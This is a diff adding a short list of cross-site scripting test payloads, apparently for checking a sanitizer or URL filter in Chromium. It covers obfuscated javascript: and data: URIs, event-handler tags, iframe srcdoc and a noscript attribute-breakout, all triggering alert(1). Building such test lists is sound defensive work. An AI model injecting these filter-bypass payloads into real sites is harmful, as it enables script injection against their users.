@@ -1,0 +1,21 @@
+# CWE-79 browser additions v1 (Task 116, D-127). Read after cwe79.txt for browser pages only, where
+# Chromium decides whether each one runs. innerHTML never runs a <script>, so most use a handler;
+# the links aim at checks that look for http anywhere, or only for a lowercase scheme.
+javascript:alert(1)
+JaVaScRiPt:alert(1)
+ javascript:alert(1)
+java	script:alert(1)
+java&#x09;script:alert(1)
+javascript&colon;alert(1)
+data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==
+vbscript:msgbox(1)
+javascript:alert(1)//https://autosp.example/
+javascript://autosp.example/%0aalert(1)
+javascript:/*http://*/alert(1)
+<img src=x oNeRrOr=alert(1)>
+<img/src=x/onerror=alert(1)>
+<svg><animate onbegin=alert(1) attributeName=x dur=1s>
+<iframe srcdoc="<script>parent.alert(1)</script>"></iframe>
+<img src=x onerror="&#97;lert(1)">
+<form action="javascript:alert(1)"><button>x</button></form>
+<noscript><p title="</noscript><img src=x onerror=alert(1)>">
